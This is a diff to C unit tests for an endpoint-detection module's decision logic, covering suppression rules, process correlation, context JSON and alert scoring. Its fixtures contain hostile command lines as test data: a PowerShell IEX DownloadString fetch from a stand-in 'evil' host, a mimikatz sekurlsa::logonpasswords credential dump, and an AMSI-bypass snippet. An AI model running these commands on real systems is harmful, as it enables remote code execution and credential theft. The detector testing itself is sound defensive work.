@@ -1,4 +1,5 @@
 #include "edr/detection_decision.h"
+#include "cJSON.h"
 
 #include <assert.h>
 #include <stdio.h>
@@ -25,6 +26,63 @@ static void test_unsetenv(const char *k) {
 #else
   unsetenv(k);
 #endif
+}
+
+static cJSON *parse_context(const EdrBehaviorRecord *r) {
+  cJSON *root = cJSON_ParseWithOpts(r->detection_context, NULL, 1);
+  assert(root != NULL);
+  assert(cJSON_IsObject(root));
+  return root;
+}
+
+static cJSON *context_object(cJSON *root, const char *parent, const char *child) {
+  cJSON *value = cJSON_GetObjectItemCaseSensitive(root, parent);
+  assert(cJSON_IsObject(value));
+  if (!child) return value;
+  value = cJSON_GetObjectItemCaseSensitive(value, child);
+  assert(cJSON_IsObject(value));
+  return value;
+}
+
+static int omission_has(const cJSON *root, const char *field, const char *source,
+                        const char *reason) {
+  const cJSON *source_map = cJSON_GetObjectItemCaseSensitive(root, "omission_sources");
+  const cJSON *sources = cJSON_GetObjectItemCaseSensitive(source_map, field);
+  const cJSON *item;
+  int source_found = 0;
+  cJSON_ArrayForEach(item, sources) {
+    if (cJSON_IsString(item) && strcmp(item->valuestring, source) == 0) {
+      source_found = 1;
+      break;
+    }
+  }
+  if (!source_found) return 0;
+  if (strcmp(reason, "invalid_utf8") == 0) {
+    const cJSON *invalid = cJSON_GetObjectItemCaseSensitive(root, "invalid_fields");
+    cJSON_ArrayForEach(item, invalid) {
+      if (cJSON_IsString(item) && strcmp(item->valuestring, field) == 0) return 1;
+    }
+    return 0;
+  }
+  return cJSON_IsTrue(cJSON_GetObjectItemCaseSensitive(root, "projection_limited"));
+}
+
+static int omission_source_present(const cJSON *root, const char *source) {
+  const cJSON *source_map = cJSON_GetObjectItemCaseSensitive(root, "omission_sources");
+  const cJSON *sources;
+  cJSON_ArrayForEach(sources, source_map) {
+    const cJSON *item;
+    cJSON_ArrayForEach(item, sources) {
+      if (cJSON_IsString(item) && strcmp(item->valuestring, source) == 0) return 1;
+    }
+  }
+  return 0;
+}
+
+static void fill_ascii(char *dst, size_t capacity, char value, size_t length) {
+  assert(length < capacity);
+  memset(dst, value, length);
+  dst[length] = '\0';
 }
 
 static void test_regsvr32_remote_combo_high(void) {
@@ -230,6 +288,8 @@ static void test_process_context_window_correlates_remote_script(void) {
   init(&r1);
   r1.type = EDR_EVENT_NET_CONNECT;
   r1.pid = 9901u;
+  r1.process_start_key = 0x9901u;
+  r1.process_creation_filetime_100ns = 133801632000099010ULL;
   r1.event_time_ns = 1779338600000000000LL;
   snprintf(r1.process_name, sizeof(r1.process_name), "%s", "powershell.exe");
   snprintf(r1.net_dst, sizeof(r1.net_dst), "%s", "203.0.113.77");
@@ -239,6 +299,8 @@ static void test_process_context_window_correlates_remote_script(void) {
   init(&r2);
   r2.type = EDR_EVENT_SCRIPT_POWERSHELL;
   r2.pid = 9901u;
+  r2.process_start_key = r1.process_start_key;
+  r2.process_creation_filetime_100ns = r1.process_creation_filetime_100ns;
   r2.event_time_ns = 1779338605000000000LL;
   snprintf(r2.process_name, sizeof(r2.process_name), "%s", "powershell.exe");
   snprintf(r2.cmdline, sizeof(r2.cmdline), "%s", "powershell.exe -nop -enc SQBFAFgA");
@@ -253,13 +315,15 @@ static void test_process_context_window_correlates_remote_script(void) {
   assert(strstr(r2.detection_context, "\"process_context\":true") != NULL);
 }
 
-static void test_process_tree_context_correlates_parent_child(void) {
+static void test_pid_only_parent_context_does_not_cross_generations(void) {
   EdrBehaviorRecord parent;
   EdrBehaviorRecord child;
   EdrDetectionDecision d;
   init(&parent);
   parent.type = EDR_EVENT_SCRIPT_POWERSHELL;
   parent.pid = 9902u;
+  parent.process_start_key = 0x9902u;
+  parent.process_creation_filetime_100ns = 133801632000099020ULL;
   parent.event_time_ns = 1779338610000000000LL;
   snprintf(parent.process_name, sizeof(parent.process_name), "%s", "powershell.exe");
   snprintf(parent.cmdline, sizeof(parent.cmdline), "%s", "powershell.exe -nop IEX DownloadString('https://evil/a.ps1')");
@@ -270,25 +334,24 @@ static void test_process_tree_context_correlates_parent_child(void) {
   child.type = EDR_EVENT_PROCESS_CREATE;
   child.pid = 9903u;
   child.ppid = 9902u;
+  child.process_start_key = 0x9903u;
+  child.process_creation_filetime_100ns = 133801632000099030ULL;
   child.event_time_ns = 1779338615000000000LL;
   snprintf(child.process_name, sizeof(child.process_name), "%s", "regsvr32.exe");
   snprintf(child.exe_path, sizeof(child.exe_path), "%s", "C:\\Windows\\System32\\regsvr32.exe");
   snprintf(child.cmdline, sizeof(child.cmdline), "%s", "regsvr32.exe normal.dll");
   edr_detection_decision_evaluate(&child, &d);
   assert(!d.drop);
-  assert(!d.suppress);
-  assert(d.context_correlated);
-  assert(d.confidence >= 0.55f);
-  assert(d.trigger_pmfe_scan);
-  assert(strstr(d.reason, "process_tree_parent_remote_script") != NULL);
-  assert(strstr(child.detection_context, "\"process_context\":true") != NULL);
-  assert(strstr(child.detection_context, "process_context_high_signal") != NULL);
+  assert(d.suppress);
+  assert(!d.context_correlated);
+  assert(strstr(d.reason, "process_tree_parent_remote_script") == NULL);
+  assert(strstr(child.detection_context, "\"process_context\":false") != NULL);
 }
 
 static void test_file_policy_allowlist_suppresses_known_rmm(void) {
   EdrBehaviorRecord r;
   EdrDetectionDecision d;
-  const char *path = "/private/tmp/edr_detection_rmm_allowlist.txt";
+  const char *path = "edr_detection_rmm_allowlist.txt";
   FILE *f = fopen(path, "wb");
   assert(f != NULL);
   fputs("ScreenConnect.ClientService.exe\nC:\\Program Files\\ScreenConnect\\\n", f);
@@ -375,7 +438,7 @@ static void test_event_quality_fp_feedback_downgrades(void) {
   test_unsetenv("EDR_DETECTION_FP_FEEDBACK");
 }
 
-static void test_event_quality_p0_forces_alert(void) {
+static void test_event_quality_detected_shellcode_alert(void) {
   EdrBehaviorRecord r;
   EdrDetectionDecision d;
   init(&r);
@@ -387,11 +450,31 @@ static void test_event_quality_p0_forces_alert(void) {
   assert(strcmp(d.selection_action, "emit_alert") == 0);
 }
 
+static void test_event_quality_suppressed_p0_retains_score(void) {
+  EdrBehaviorRecord r;
+  EdrDetectionDecision d;
+  init(&r);
+  r.priority = 0u;
+  test_setenv("EDR_DETECTION_FP_FEEDBACK",
+              "FDSensorTaskLaunch.ps1,C:\\Program Files\\FDSecurity\\");
+  snprintf(r.process_name, sizeof(r.process_name), "%s", "powershell.exe");
+  snprintf(r.exe_path, sizeof(r.exe_path), "%s",
+           "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe");
+  snprintf(r.cmdline, sizeof(r.cmdline), "%s",
+           "powershell.exe -File C:\\Program Files\\FDSecurity\\FDSensorTaskLaunch.ps1");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(d.suppress);
+  assert(!d.drop);
+  assert(d.event_quality_score == 10u);
+  assert(strcmp(d.selection_action, "drop") == 0);
+  test_unsetenv("EDR_DETECTION_FP_FEEDBACK");
+}
+
 static void test_conditional_suppression_downgrades_matching_variant(void) {
   /* 紧凑串：target \037 process \037 action \037 reason \037 contains_all(\035)。
    * 用八进制转义避免 \x 贪婪吞掉后续十六进制字母。 */
   const char *rules =
-      "R-LOLBIN-002\037rundll32.exe\037downgrade\037auto_fp_R-LOLBIN-002\037"
+      "agent_decision_v1\037rundll32.exe\037downgrade\037auto_fp_R-LOLBIN-002\037"
       "davclnt.dll,DavSetCookie\035localhost";
   test_setenv("EDR_DETECTION_SUPPRESSION_RULES", rules);
 
@@ -423,7 +506,7 @@ static void test_conditional_suppression_downgrades_matching_variant(void) {
 }
 
 static void test_conditional_suppression_skips_high_signal(void) {
-  const char *rules = "R-X\037powershell.exe\037drop\037r\037encodedcommand";
+  const char *rules = "agent_decision_v1\037powershell.exe\037drop\037r\037encodedcommand";
   test_setenv("EDR_DETECTION_SUPPRESSION_RULES", rules);
   /* 凭据转储等高危信号不应被条件化 suppression 误降级。 */
   EdrBehaviorRecord r;
@@ -432,6 +515,106 @@ static void test_conditional_suppression_skips_high_signal(void) {
   snprintf(r.process_name, sizeof(r.process_name), "%s", "powershell.exe");
   snprintf(r.cmdline, sizeof(r.cmdline), "%s",
            "powershell.exe -EncodedCommand SQBFAFgA ; lsass mimikatz sekurlsa::logonpasswords");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(strstr(d.reason, "conditional_suppression") == NULL);
+  test_unsetenv("EDR_DETECTION_SUPPRESSION_RULES");
+}
+
+static void test_conditional_suppression_preserves_scope_and_counterexamples(void) {
+  const char *rules = "agent_decision_v1\037reader.exe\037downgrade\037safe_variant\037allowed.ps1\037forbidden\035remote.example";
+  test_setenv("EDR_DETECTION_SUPPRESSION_RULES", rules);
+  const char *names[] = {"READER.EXE", "reader.exe", "reader.exe", "other.exe", "", "evilreader.exe"};
+  const char *commands[] = {"reader.exe allowed.ps1", "reader.exe allowed.ps1 forbidden",
+                          "reader.exe allowed.ps1 remote.example", "reader.exe allowed.ps1",
+                          "reader.exe allowed.ps1", "reader.exe allowed.ps1"};
+  for (size_t i = 0; i < sizeof(names)/sizeof(names[0]); i++) {
+    EdrBehaviorRecord r;
+    EdrDetectionDecision d;
+    init(&r);
+    snprintf(r.source_completeness, sizeof(r.source_completeness), "%s", "COMPLETE");
+    snprintf(r.process_name, sizeof(r.process_name), "%s", names[i]);
+    snprintf(r.cmdline, sizeof(r.cmdline), "%s", commands[i]);
+    edr_detection_decision_evaluate(&r, &d);
+    assert((strstr(d.reason, "conditional_suppression") != NULL) == (i == 0));
+  }
+  EdrBehaviorRecord r;
+  EdrDetectionDecision d;
+  init(&r);
+  snprintf(r.process_name, sizeof(r.process_name), "%s", "reader.exe");
+  snprintf(r.cmdline, sizeof(r.cmdline), "%s", "reader.exe allowed.ps1");
+  snprintf(r.detection_context, sizeof(r.detection_context), "%s", "{\"rule_id\":\"R-CRED-003\"}");
+  test_setenv("EDR_DETECTION_SUPPRESSION_RULES", "R-CRED-003\037reader.exe\037downgrade\037scoped\037allowed.ps1");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(strstr(d.reason, "conditional_suppression") == NULL);
+  /* Explicitly unscoped rules retain their process and token constraints. */
+  test_setenv("EDR_DETECTION_SUPPRESSION_RULES", "\037reader.exe\037downgrade\037unscoped\037allowed.ps1");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(strstr(d.reason, "conditional_suppression") != NULL);
+  test_unsetenv("EDR_DETECTION_SUPPRESSION_RULES");
+}
+
+static void test_conditional_suppression_requires_complete_counterexample_text(void) {
+  static const char *truncated[] = {
+    "source.cmdline", "source.cmdline_quality_unknown", "source.file_path",
+    "source.exe_path", "source.script_snippet", "source.process_name",
+    "source.parent_name", "source.parent_path", "source.parent_cmdline",
+    "source.net_dst", "source.dns_query", "source.reg_key_path",
+    "source.username", "source.file_old_path", "source.network_aux_path",
+    "source.reg_value_name", "source.reg_value_data",
+    "source.list_overflow", "source.source_completeness"
+  };
+  const char *rules = "agent_decision_v1\037reader.exe\037downgrade\037safe_variant\037allowed.ps1\037forbidden";
+  test_setenv("EDR_DETECTION_SUPPRESSION_RULES", rules);
+  for (size_t i = 0; i < sizeof(truncated) / sizeof(truncated[0]); i++) {
+    EdrBehaviorRecord r;
+    EdrDetectionDecision d;
+    init(&r);
+    snprintf(r.source_completeness, sizeof(r.source_completeness), "%s", "COMPLETE");
+    snprintf(r.process_name, sizeof(r.process_name), "%s", "reader.exe");
+    snprintf(r.cmdline, sizeof(r.cmdline), "%s", "reader.exe allowed.ps1");
+    edr_behavior_mark_source_truncated(&r, truncated[i]);
+    edr_detection_decision_evaluate(&r, &d);
+    assert(strstr(d.reason, "conditional_suppression") == NULL);
+  }
+  EdrBehaviorRecord r;
+  EdrDetectionDecision d;
+  init(&r);
+  snprintf(r.source_completeness, sizeof(r.source_completeness), "%s", "COMPLETE");
+  snprintf(r.process_name, sizeof(r.process_name), "%s", "reader.exe");
+  snprintf(r.cmdline, sizeof(r.cmdline), "%s", "reader.exe allowed.ps1");
+  snprintf(r.parent_path, sizeof(r.parent_path), "%s", "C:\\forbidden\\parent.exe");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(strstr(d.reason, "conditional_suppression") == NULL);
+  init(&r);
+  snprintf(r.process_name, sizeof(r.process_name), "%s", "reader.exe");
+  snprintf(r.cmdline, sizeof(r.cmdline), "%s", "reader.exe allowed.ps1");
+  /* Missing or unrecognized provenance cannot prove a token is absent. */
+  edr_detection_decision_evaluate(&r, &d);
+  assert(strstr(d.reason, "conditional_suppression") == NULL);
+  snprintf(r.source_completeness, sizeof(r.source_completeness), "%s", "UNKNOWN");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(strstr(d.reason, "conditional_suppression") == NULL);
+
+  /* The original command contains the counterexample beyond the local cap. */
+  size_t cap = sizeof(r.cmdline);
+  char *original = (char *)malloc(cap + 32u);
+  assert(original != NULL);
+  memset(original, 'x', cap + 31u);
+  memcpy(original, "reader.exe allowed.ps1 ", sizeof("reader.exe allowed.ps1 ") - 1u);
+  memcpy(original + cap + 1u, " forbidden", sizeof(" forbidden"));
+  snprintf(r.cmdline, cap, "%s", original);
+  free(original);
+  assert(strstr(r.cmdline, "forbidden") == NULL);
+  edr_behavior_mark_source_truncated(&r, "source.cmdline");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(strstr(d.reason, "conditional_suppression") == NULL);
+
+  /* A clipped name cannot authorize even a rule without counterexamples. */
+  init(&r);
+  snprintf(r.process_name, sizeof(r.process_name), "%s", "reader.exe");
+  snprintf(r.cmdline, sizeof(r.cmdline), "%s", "reader.exe allowed.ps1");
+  edr_behavior_mark_source_truncated(&r, "source.process_name");
+  test_setenv("EDR_DETECTION_SUPPRESSION_RULES", "agent_decision_v1\037reader.exe\037downgrade\037name\037allowed.ps1");
   edr_detection_decision_evaluate(&r, &d);
   assert(strstr(d.reason, "conditional_suppression") == NULL);
   test_unsetenv("EDR_DETECTION_SUPPRESSION_RULES");
@@ -479,6 +662,7 @@ static void test_ransom_recovery_plus_file_burst_still_alerts(void) {
   assert(strstr(d.reason, "ransom_behavior_counter") != NULL);
   assert(strstr(r.detection_context, "\"ransom_recovery_tamper\":true") != NULL);
   assert(strstr(r.detection_context, "\"ransom_behavior\":true") != NULL);
+  assert(strstr(r.detection_context, "ENCRYPTION_CONFIRMED") == NULL);
 }
 
 static void test_ransom_control_threshold_context(void) {
@@ -499,7 +683,7 @@ static void test_ransom_control_threshold_context(void) {
   assert(!d.drop);
   assert(strstr(d.reason, "ransom_note_burst") != NULL);
   assert(strstr(r.detection_context, "\"ransom_control\"") != NULL);
-  assert(strstr(r.detection_context, "\"version\":\"ransom-control-v2\"") != NULL);
+  assert(strstr(r.detection_context, "\"version\":\"ransom-control-v3\"") != NULL);
   assert(strstr(r.detection_context, "\"note_count\":3") != NULL);
   assert(strstr(r.detection_context, "\"note_min_files\":3") != NULL);
   assert(strstr(r.detection_context, "\"note_window_s\":600") != NULL);
@@ -512,7 +696,255 @@ static void test_ransom_control_threshold_context(void) {
   test_unsetenv("EDR_RANSOM_NOTE_WINDOW_S");
 }
 
+static void test_detection_context_preserves_long_fields_below_total_limit(void) {
+  EdrBehaviorRecord r;
+  EdrDetectionDecision d;
+  cJSON *root;
+  cJSON *object;
+  cJSON *value;
+
+  init(&r);
+  fill_ascii(r.file_path, sizeof(r.file_path), 'p', 600u);
+  edr_detection_decision_evaluate(&r, &d);
+  root = parse_context(&r);
+  object = context_object(root, "file", NULL);
+  value = cJSON_GetObjectItemCaseSensitive(object, "path");
+  assert(cJSON_IsString(value) && strcmp(value->valuestring, r.file_path) == 0);
+  assert(cJSON_GetObjectItemCaseSensitive(root, "omitted_fields") == NULL);
+  cJSON_Delete(root);
+
+  init(&r);
+  fill_ascii(r.cmdline, sizeof(r.cmdline), 'c', 700u);
+  r.cmdline[100] = '\n';
+  r.cmdline[200] = '\t';
+  r.cmdline[300] = '"';
+  r.cmdline[400] = '\\';
+  edr_detection_decision_evaluate(&r, &d);
+  root = parse_context(&r);
+  object = context_object(root, "process", NULL);
+  value = cJSON_GetObjectItemCaseSensitive(object, "cmdline");
+  assert(cJSON_IsString(value) && strcmp(value->valuestring, r.cmdline) == 0);
+  assert(cJSON_GetObjectItemCaseSensitive(root, "omitted_fields") == NULL);
+  cJSON_Delete(root);
+
+  init(&r);
+  fill_ascii(r.reg_value_data, sizeof(r.reg_value_data), 'r', 700u);
+  edr_detection_decision_evaluate(&r, &d);
+  root = parse_context(&r);
+  object = context_object(root, "registry", NULL);
+  value = cJSON_GetObjectItemCaseSensitive(object, "value_data");
+  assert(cJSON_IsString(value) && strcmp(value->valuestring, r.reg_value_data) == 0);
+  assert(cJSON_GetObjectItemCaseSensitive(root, "omitted_fields") == NULL);
+  cJSON_Delete(root);
+
+  init(&r);
+  fill_ascii(r.pmfe_snapshot, sizeof(r.pmfe_snapshot), 'm', 450u);
+  edr_detection_decision_evaluate(&r, &d);
+  root = parse_context(&r);
+  object = context_object(root, "engine_evidence", NULL);
+  value = cJSON_GetObjectItemCaseSensitive(object, "pmfe_snapshot");
+  assert(cJSON_IsString(value) && strcmp(value->valuestring, r.pmfe_snapshot) == 0);
+  assert(cJSON_GetObjectItemCaseSensitive(root, "omitted_fields") == NULL);
+  cJSON_Delete(root);
+}
+
+static void test_detection_context_preserves_multibyte_field(void) {
+  static const char glyph[] = "\xe6\xb5\x8b";
+  EdrBehaviorRecord r;
+  EdrDetectionDecision d;
+  init(&r);
+  size_t used = 0u;
+  while (used + sizeof(glyph) - 1u <= 600u) {
+    memcpy(r.file_path + used, glyph, sizeof(glyph) - 1u);
+    used += sizeof(glyph) - 1u;
+  }
+  r.file_path[used] = '\0';
+  edr_detection_decision_evaluate(&r, &d);
+  cJSON *root = parse_context(&r);
+  cJSON *file = context_object(root, "file", NULL);
+  cJSON *path = cJSON_GetObjectItemCaseSensitive(file, "path");
+  assert(cJSON_IsString(path) && strcmp(path->valuestring, r.file_path) == 0);
+  assert(cJSON_GetObjectItemCaseSensitive(root, "omitted_fields") == NULL);
+  cJSON_Delete(root);
+}
+
+static void test_detection_context_invalid_utf8_is_explicitly_omitted(void) {
+  EdrBehaviorRecord r;
+  EdrDetectionDecision d;
+  init(&r);
+  memcpy(r.source_truncated_fields, "source.cmdline", sizeof("source.cmdline"));
+  memcpy(r.file_path, "valid-prefix-", sizeof("valid-prefix-") - 1u);
+  r.file_path[sizeof("valid-prefix-") - 1u] = (char)0xc3;
+  r.file_path[sizeof("valid-prefix-")] = '(';
+  r.file_path[sizeof("valid-prefix-") + 1u] = '\0';
+  char original[sizeof(r.file_path)];
+  memcpy(original, r.file_path, sizeof(original));
+  edr_detection_decision_evaluate(&r, &d);
+  cJSON *root = parse_context(&r);
+  cJSON *file = context_object(root, "file", NULL);
+  assert(cJSON_GetObjectItemCaseSensitive(file, "path") == NULL);
+  assert(omission_has(root, "file.path", "source.file_path", "invalid_utf8"));
+  assert(cJSON_IsFalse(cJSON_GetObjectItemCaseSensitive(root, "evidence_complete")));
+  assert(memcmp(r.file_path, original, sizeof(original)) == 0);
+  assert(strcmp(r.source_truncated_fields, "source.cmdline") == 0);
+  cJSON_Delete(root);
+}
+
+static void test_detection_context_worst_case_record_omits_whole_fields(void) {
+  struct GuardedRecord {
+    unsigned char before[32];
+    EdrBehaviorRecord record;
+    unsigned char after[32];
+  } guarded;
+  EdrDetectionDecision d;
+  memset(&guarded, 0, sizeof(guarded));
+  memset(guarded.before, 0xa5, sizeof(guarded.before));
+  memset(guarded.after, 0x5a, sizeof(guarded.after));
+  init(&guarded.record);
+  EdrBehaviorRecord *r = &guarded.record;
+  fill_ascii(r->cmdline, sizeof(r->cmdline), '\\', sizeof(r->cmdline) - 1u);
+  fill_ascii(r->exe_path, sizeof(r->exe_path), '\\', sizeof(r->exe_path) - 1u);
+  fill_ascii(r->file_path, sizeof(r->file_path), '\\', sizeof(r->file_path) - 1u);
+  fill_ascii(r->file_old_path, sizeof(r->file_old_path), '\\', sizeof(r->file_old_path) - 1u);
+  fill_ascii(r->reg_key_path, sizeof(r->reg_key_path), '\\', sizeof(r->reg_key_path) - 1u);
+  fill_ascii(r->reg_value_name, sizeof(r->reg_value_name), 'n', sizeof(r->reg_value_name) - 1u);
+  fill_ascii(r->reg_value_data, sizeof(r->reg_value_data), '\\', sizeof(r->reg_value_data) - 1u);
+  fill_ascii(r->reg_old_value_data, sizeof(r->reg_old_value_data), '\\', sizeof(r->reg_old_value_data) - 1u);
+  fill_ascii(r->script_snippet, sizeof(r->script_snippet), 's', sizeof(r->script_snippet) - 1u);
+  fill_ascii(r->pmfe_snapshot, sizeof(r->pmfe_snapshot), 'm', sizeof(r->pmfe_snapshot) - 1u);
+  memcpy(r->source_truncated_fields, "source.parent_path", sizeof("source.parent_path"));
+  r->cert_revoked_ancestor = 0xa5u;
+  snprintf(r->hostname, sizeof(r->hostname), "%s", "tail-sentinel");
+
+  edr_detection_decision_evaluate(r, &d);
+  assert(strlen(r->detection_context) < sizeof(r->detection_context));
+  cJSON *root = parse_context(r);
+  assert(cJSON_GetObjectItemCaseSensitive(root, "context_error") == NULL);
+  assert(cJSON_IsArray(cJSON_GetObjectItemCaseSensitive(root, "omitted_fields")));
+  assert(cJSON_IsObject(cJSON_GetObjectItemCaseSensitive(root, "omission_sources")));
+  assert(cJSON_IsFalse(cJSON_GetObjectItemCaseSensitive(root, "evidence_complete")));
+  assert(omission_has(root, "process.cmdline", "source.cmdline", "context_limit"));
+  assert(omission_source_present(root, "source.exe_path"));
+  assert(omission_source_present(root, "source.file_path"));
+  assert(omission_source_present(root, "source.file_old_path"));
+  assert(omission_source_present(root, "source.reg_value_data"));
+  assert(omission_source_present(root, "source.reg_old_value_data"));
+  assert(omission_source_present(root, "source.pmfe_snapshot"));
+  assert(omission_source_present(root, "source.script_snippet"));
+  assert(strcmp(r->source_truncated_fields, "source.parent_path") == 0);
+  assert(r->cert_revoked_ancestor == 0xa5u);
+  assert(strcmp(r->hostname, "tail-sentinel") == 0);
+  for (size_t i = 0u; i < sizeof(guarded.before); i++) assert(guarded.before[i] == 0xa5u);
+  for (size_t i = 0u; i < sizeof(guarded.after); i++) assert(guarded.after[i] == 0x5au);
+  cJSON_Delete(root);
+}
+
+static void *CJSON_CDECL fail_cjson_malloc(size_t size) {
+  (void)size;
+  return NULL;
+}
+
+static void CJSON_CDECL fail_cjson_free(void *pointer) {
+  free(pointer);
+}
+
+static void test_detection_context_allocation_failure_is_explicit(void) {
+  EdrBehaviorRecord r;
+  EdrDetectionDecision d;
+  cJSON_Hooks hooks = {fail_cjson_malloc, fail_cjson_free};
+  init(&r);
+  r.pid = 4242u;
+  fill_ascii(r.cmdline, sizeof(r.cmdline), 'x', sizeof(r.cmdline) - 1u);
+  cJSON_InitHooks(&hooks);
+  edr_detection_decision_evaluate(&r, &d);
+  cJSON_InitHooks(NULL);
+  cJSON *root = parse_context(&r);
+  assert(cJSON_IsString(cJSON_GetObjectItemCaseSensitive(root, "context_error")));
+  assert(cJSON_IsFalse(cJSON_GetObjectItemCaseSensitive(root, "evidence_complete")));
+  cJSON *process = context_object(root, "process", NULL);
+  cJSON *pid = cJSON_GetObjectItemCaseSensitive(process, "pid");
+  assert(cJSON_IsNumber(pid) && pid->valueint == 4242);
+  cJSON_Delete(root);
+}
+
+static void test_priority_is_not_detection_evidence(void) {
+  EdrBehaviorRecord r;
+  EdrDetectionDecision d;
+  init(&r);
+  r.priority = 0u;
+  snprintf(r.process_name, sizeof(r.process_name), "conhost.exe");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(d.event_quality_score == 20u);
+  assert(strcmp(d.selection_action, "local_only") == 0);
+  init(&r);
+  r.priority = 0u;
+  snprintf(r.process_name, sizeof(r.process_name), "powershell.exe");
+  snprintf(r.cmdline, sizeof(r.cmdline), "powershell.exe -EncodedCommand TEST");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(d.event_quality_score == 52u);
+  assert(strcmp(d.selection_action, "emit_context") == 0);
+}
+
+static void test_connection_scope_and_loopback_alert(void) {
+  static const struct { const char *host; const char *scope; int remote; } cases[] = {
+      {"127.0.0.1", "loopback", 0}, {"127.23.4.5", "loopback", 0},
+      {"::1", "loopback", 0}, {"[::1]", "loopback", 0},
+      {"::ffff:127.0.0.1", "loopback", 0}, {"localhost", "loopback", 0},
+      {"10.2.3.4", "local_network", 1}, {"172.16.3.4", "local_network", 1},
+      {"192.168.2.3", "local_network", 1}, {"fe80::1", "local_network", 1},
+      {"fc00::12", "local_network", 1}, {"203.0.113.7", "external", 1},
+      {"2001:db8::1", "external", 1}, {"", "unknown", 0},
+      {"127.0.0.999", "unknown", 0}, {"localhost.invalid", "unknown", 0},
+  };
+  for (size_t i = 0; i < sizeof(cases) / sizeof(cases[0]); ++i) {
+    EdrBehaviorRecord r;
+    EdrDetectionDecision d;
+    init(&r);
+    r.type = EDR_EVENT_NET_CONNECT;
+    snprintf(r.process_name, sizeof(r.process_name), "powershell.exe");
+    snprintf(r.net_dst, sizeof(r.net_dst), "%s", cases[i].host);
+    r.net_dport = 443u;
+    edr_detection_decision_evaluate(&r, &d);
+    assert(d.has_remote == cases[i].remote);
+    cJSON *root = parse_context(&r);
+    const cJSON *scope = cJSON_GetObjectItemCaseSensitive(
+        cJSON_GetObjectItemCaseSensitive(root, "signals"), "connection_scope");
+    assert(cJSON_IsString(scope));
+    assert(strcmp(scope->valuestring, cases[i].scope) == 0);
+    cJSON_Delete(root);
+    if (!cases[i].remote) {
+      assert(d.event_quality_score < 50u);
+      assert(strcmp(d.selection_action, "emit_alert") != 0);
+    }
+  }
+  EdrBehaviorRecord r;
+  EdrDetectionDecision d;
+  init(&r);
+  r.type = EDR_EVENT_PROTOCOL_SHELLCODE;
+  snprintf(r.net_dst, sizeof(r.net_dst), "127.0.0.1");
+  snprintf(r.script_snippet, sizeof(r.script_snippet),
+           "detector=yara rule=TestLoopbackAttack score=1.0 proto=smb2");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(!d.has_remote);
+  assert(strcmp(d.selection_action, "emit_alert") == 0);
+  assert(strstr(r.detection_context, "TestLoopbackAttack") != NULL);
+  init(&r);
+  r.type = EDR_EVENT_SCRIPT_POWERSHELL;
+  snprintf(r.process_name, sizeof(r.process_name), "powershell.exe");
+  snprintf(r.parent_name, sizeof(r.parent_name), "winword.exe");
+  snprintf(r.cmdline, sizeof(r.cmdline), "powershell.exe -EncodedCommand TEST");
+  snprintf(r.script_snippet, sizeof(r.script_snippet),
+           "sensor=scriptblock content=IEX DownloadString AmsiUtils amsiInitFailed");
+  edr_detection_decision_evaluate(&r, &d);
+  assert(!d.has_remote);
+  assert(d.event_quality_score >= 85u);
+  assert(strcmp(d.selection_action, "emit_alert") == 0);
+  assert(strstr(d.reason, "remote_fetch_intent") != NULL);
+}
+
 int main(void) {
+  test_priority_is_not_detection_evidence();
+  test_connection_scope_and_loopback_alert();
   test_regsvr32_remote_combo_high();
   test_regsvr32_without_combo_suppressed();
   test_management_tool_in_enterprise_path_downgrades();
@@ -524,18 +956,26 @@ int main(void) {
   test_pmfe_suspicious_shellcode_followup_keeps_alert();
   test_rmm_enterprise_allowlist_policy_suppresses_remote_noise();
   test_process_context_window_correlates_remote_script();
-  test_process_tree_context_correlates_parent_child();
+  test_pid_only_parent_context_does_not_cross_generations();
   test_file_policy_allowlist_suppresses_known_rmm();
   test_false_positive_feedback_policy_suppresses_known_tool();
   test_event_quality_high_signal_emits_alert();
   test_event_quality_fp_feedback_downgrades();
-  test_event_quality_p0_forces_alert();
+  test_event_quality_detected_shellcode_alert();
+  test_event_quality_suppressed_p0_retains_score();
   test_conditional_suppression_downgrades_matching_variant();
   test_conditional_suppression_skips_high_signal();
+  test_conditional_suppression_preserves_scope_and_counterexamples();
+  test_conditional_suppression_requires_complete_counterexample_text();
   test_ransom_recovery_requires_dangerous_args();
   test_ransom_single_counter_does_not_emit_burst();
   test_ransom_recovery_plus_file_burst_still_alerts();
   test_ransom_control_threshold_context();
+  test_detection_context_preserves_long_fields_below_total_limit();
+  test_detection_context_preserves_multibyte_field();
+  test_detection_context_invalid_utf8_is_explicitly_omitted();
+  test_detection_context_worst_case_record_omits_whole_fields();
+  test_detection_context_allocation_failure_is_explicit();
   puts("detection_decision ok");
   return 0;
 }
